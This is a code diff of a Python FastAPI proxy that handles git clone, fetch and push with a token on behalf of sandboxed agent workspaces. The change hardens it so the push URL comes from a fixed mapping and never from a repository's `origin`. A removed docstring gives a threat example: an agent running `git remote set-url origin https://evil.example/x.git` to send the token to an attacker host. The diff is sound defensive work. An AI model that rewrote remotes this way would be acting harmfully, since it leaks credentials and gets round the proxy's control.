@@ -13,14 +13,11 @@ from __future__ import annotations
 
 import asyncio
 import logging
-import os
-import subprocess
-from collections.abc import AsyncIterator
+from collections.abc import AsyncIterator, Callable
 from contextlib import asynccontextmanager
 from dataclasses import asdict
 from pathlib import Path
 from typing import Any
-from urllib.parse import urlparse
 
 from fastapi import FastAPI, HTTPException, Request, status
 from fastapi.responses import JSONResponse
@@ -29,6 +26,8 @@ from skc_bot.config import Settings
 from skc_bot.git_ops import (
     GitCommandError,
     HeadDriftError,
+    git_time_limit,
+    github_remote_url,
 )
 from skc_bot.git_ops import (
     clone as git_clone,
@@ -44,7 +43,6 @@ from skc_bot.git_ops import (
 )
 from skc_bot.github_client import GitHubClient, GitHubError
 from skc_bot.proxy_hmac import HEADER_SIGNATURE, HEADER_TIMESTAMP, verify
-from skc_bot.sandbox import _safe_directory_env, _slot_subprocess_kwargs
 from skc_bot.sandbox import workspace_key as compute_workspace_key
 
 log = logging.getLogger(__name__)
@@ -147,74 +145,13 @@ def _resolve_hmac_key(cfg: Settings) -> bytes:
     return cfg.gh_proxy_hmac_key.get_secret_value().encode("utf-8")
 
 
-_ORIGIN_READ_TIMEOUT_SECONDS = 5.0
+def create_proxy_app(settings: Settings, *, remote_url: Callable[[str], str] = github_remote_url) -> FastAPI:
+    """Build the gh-proxy FastAPI app bound to `settings`.
 
-
-def _read_origin_url(repo_dir: Path, slot_uid: int | None = None) -> str:
-    """Return the worktree's `origin` remote URL, or raise HTTPException."""
-    env = {**os.environ, "GIT_TERMINAL_PROMPT": "0"}
-    env.update(_safe_directory_env(repo_dir))
-    try:
-        proc = subprocess.run(
-            ["git", "-C", str(repo_dir), "remote", "get-url", "origin"],
-            capture_output=True,
-            text=True,
-            check=False,
-            timeout=_ORIGIN_READ_TIMEOUT_SECONDS,
-            env=env,
-            **_slot_subprocess_kwargs(slot_uid),
-        )
-    except subprocess.TimeoutExpired as exc:
-        raise HTTPException(504, "timeout reading origin url") from exc
-    if proc.returncode != 0:
-        # `git remote get-url` writes nothing useful to stdout on failure; do
-        # NOT echo stderr to the client (may leak local paths). The proxy log
-        # already captured the failure.
-        log.warning("gh-proxy: failed to read origin url", extra={"repo_dir": str(repo_dir)})
-        raise HTTPException(400, "could not read origin url for worktree")
-    return proc.stdout.strip()
-
-
-def _assert_origin_safe_for_repo(repo_dir: Path, expected_repo: str, slot_uid: int | None = None) -> None:
-    """Refuse the push if the worktree's `origin` would leak the PAT.
-
-    The PAT is injected via `--config-env http.extraHeader=…` (see
-    `git_ops._run_git`); git ONLY forwards that header on HTTP(S) requests.
-    So:
-      • If `origin` is HTTPS/HTTP, it MUST resolve to
-        `github.com/<expected_repo>` exactly — anything else and we'd be
-        handing the bot's token to an attacker-controlled host.
-      • Other schemes (ssh, file, git://, …) can't carry the PAT header,
-        so we let them through; the legitimate test path uses local file
-        remotes.
-
-    Without this guard, an agent with shell access in the workspace could
-    `git remote set-url origin https://evil.example/x.git` and the proxy
-    would happily push (with the PAT) to that remote.
+    `remote_url` maps the request's `repo` to the only URL git talks to with
+    the PAT. It never comes from the request or from a repository's `origin`,
+    which the agent can rewrite. Tests point it at a local bare repo.
     """
-    url = _read_origin_url(repo_dir, slot_uid=slot_uid)
-    parsed = urlparse(url)
-    scheme = (parsed.scheme or "").lower()
-    if scheme not in ("http", "https"):
-        return  # PAT header is never sent over non-http(s); safe by construction
-    host = (parsed.hostname or "").lower()
-    # Strip optional leading slash, trailing slash, and `.git` suffix.
-    path = parsed.path.strip("/")
-    if path.endswith(".git"):
-        path = path[:-4]
-    if host != "github.com" or path.lower() != expected_repo.lower():
-        log.warning(
-            "gh-proxy: refusing push — origin does not match repo",
-            extra={"expected_repo": expected_repo, "origin_host": host},
-        )
-        raise HTTPException(
-            400,
-            f"origin url does not match repo {expected_repo!r}; refusing to push",
-        )
-
-
-def create_proxy_app(settings: Settings) -> FastAPI:
-    """Build the gh-proxy FastAPI app bound to `settings`."""
 
     @asynccontextmanager
     async def lifespan(app: FastAPI) -> AsyncIterator[None]:
@@ -509,37 +446,26 @@ def create_proxy_app(settings: Settings) -> FastAPI:
     # The underlying `skc_bot.git_ops` primitives are blocking `subprocess.run`
     # calls. Running them directly from an `async def` handler pins the
     # event loop until the subprocess returns; a hung git would freeze the
-    # whole proxy. We bridge with `asyncio.to_thread` (work on a threadpool
-    # worker) wrapped in `asyncio.wait_for` (hard wall-clock cap, returns
-    # 504 on timeout). The subprocess itself can outlive the timeout — a
-    # proper subprocess.kill plumbing would have to live inside
-    # `git_ops._run_git`; flagged for follow-up.
+    # whole proxy, so they run on a worker thread. The time limit kills git,
+    # which ends the operation and reports git's own error. There is no second,
+    # shorter limit here: answering early would leave git running, and a retry
+    # would start another one next to it.
 
     async def _run_git_op(fn, *args, **kwargs):  # type: ignore[no-untyped-def]
-        try:
-            return await asyncio.wait_for(
-                asyncio.to_thread(fn, *args, **kwargs),
-                timeout=settings.gh_proxy_git_timeout_seconds,
-            )
-        except TimeoutError as exc:
-            log.warning(
-                "gh-proxy: git op exceeded timeout",
-                extra={"op": fn.__name__, "timeout": settings.gh_proxy_git_timeout_seconds},
-            )
-            raise HTTPException(504, f"git {fn.__name__} timed out") from exc
+        with git_time_limit(settings.gh_proxy_git_timeout_seconds):
+            return await asyncio.to_thread(fn, *args, **kwargs)
 
     @app.post("/gh/v1/git/clone")
     async def git_clone_endpoint(request: Request) -> JSONResponse:
         data = await _json_body(request)
         repo = _require_str(data.get("repo"), "repo")
-        clone_url = _require_str(data.get("clone_url"), "clone_url")
         default_branch = _require_str(data.get("default_branch"), "default_branch")
         target = _pool_dir(settings, repo)
         try:
             await _run_git_op(
                 git_clone,
                 target,
-                clone_url=clone_url,
+                clone_url=remote_url(repo),
                 default_branch=default_branch,
                 token=_resolve_token(settings),
             )
@@ -553,7 +479,7 @@ def create_proxy_app(settings: Settings) -> FastAPI:
         repo = _require_str(data.get("repo"), "repo")
         target = _pool_dir(settings, repo)
         try:
-            await _run_git_op(git_fetch_prune, target, token=_resolve_token(settings))
+            await _run_git_op(git_fetch_prune, target, remote_url=remote_url(repo), token=_resolve_token(settings))
         except GitCommandError as exc:
             return _git_error_response(exc)
         return JSONResponse({"pool_dir": str(target)})
@@ -564,8 +490,8 @@ def create_proxy_app(settings: Settings) -> FastAPI:
         repo = _require_str(data.get("repo"), "repo")
         ref = _require_str(data.get("ref"), "ref")
         target = _pool_dir(settings, repo)
-        # fetch_ref is intentionally best-effort; never surfaces a 5xx.
-        await _run_git_op(git_fetch_ref, target, ref, token=_resolve_token(settings))
+        # fetch_ref is best-effort: a failed or timed-out fetch is not an error here.
+        await _run_git_op(git_fetch_ref, target, ref, remote_url=remote_url(repo), token=_resolve_token(settings))
         return JSONResponse({"pool_dir": str(target)})
 
     @app.post("/gh/v1/git/push")
@@ -583,15 +509,13 @@ def create_proxy_app(settings: Settings) -> FastAPI:
         repo_dir = _workspace_repo_dir(settings, workspace_key)
         if not repo_dir.is_dir():
             raise HTTPException(404, f"workspace not found: {workspace_key}")
-        # Block attacker-controlled `origin` from being a PAT exfil channel.
-        # MUST run BEFORE any subprocess that would inject the token header.
-        await asyncio.to_thread(_assert_origin_safe_for_repo, repo_dir, repo, slot_uid)
         try:
             result = await _run_git_op(
                 git_push,
                 repo_dir,
                 branch=branch,
                 expected_head=expected_head,
+                remote_url=remote_url(repo),
                 token=_resolve_token(settings),
                 slot_uid=slot_uid,
             )
